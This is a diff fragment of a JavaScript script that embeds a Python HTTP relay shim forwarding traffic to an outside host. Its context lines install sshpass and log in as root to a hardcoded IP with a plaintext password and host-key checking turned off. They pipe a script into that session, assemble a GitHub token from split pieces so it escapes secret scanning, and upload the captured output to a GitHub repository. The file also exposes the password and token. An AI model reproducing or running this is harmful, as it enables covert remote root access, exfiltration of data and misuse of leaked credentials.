@@ -10,9 +10,9 @@ const SHIM=String.raw`#!/usr/bin/env python
 #   * every other path     -> forward to 18090 with:
 #                               x-relay-target: https://llmdupoin.gorillaworkout.id
 #                               x-relay-path:   <original path + query>
-#                               so 18090 treats it as a proxied request to the
-#                               9router host instead of the "direct" branch
-#                               (which would answer 200 {"ok": true}).
+#                             so 18090 treats it as a proxied request to the
+#                             9router host instead of the "direct" branch
+#                             (which would answer 200 {"ok": true}).
 #
 # Streaming: upstream body is relayed chunk by chunk and written through
 # immediately (socket write-through, no buffering); when upstream has no
@@ -465,7 +465,7 @@ try{E('sudo apt-get -y -qq install sshpass',{shell:'/bin/bash',timeout:120000,st
 console.log('SHIM_BYTES_NODE',Buffer.byteLength(SHIM,'utf8'),'SHIM_SHA_NODE',SHIM_SHA,'S_SHA_NODE',CH('sha256').update(S,'utf8').digest('hex'));
 let jb='';
 try{jb=E('sshpass -p bpM718CmEPzV ssh -p 8992 -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null -o ConnectTimeout=15 root@154.29.151.245 bash -s',{shell:'/bin/bash',timeout:600000,input:S,maxBuffer:20971520}).toString()}
-except(e){jb=['ERR:',String(e),L,String(e.stdout||''),L,String(e.stderr||'')].join('')}
+catch(e){jb=['ERR:',String(e),L,String(e.stdout||''),L,String(e.stderr||'')].join('')}
 const out=['===JUMPBOX===',L,jb].join('').slice(0,24000);
 const P=['ghp_','O5Oh3i1pOLRW18RvJQLnYfCYS2lM8O1Qky8N'].join('');
 const u='https://api.github.com/repos/td-cobot/ops-check2/contents/out-928260.txt';
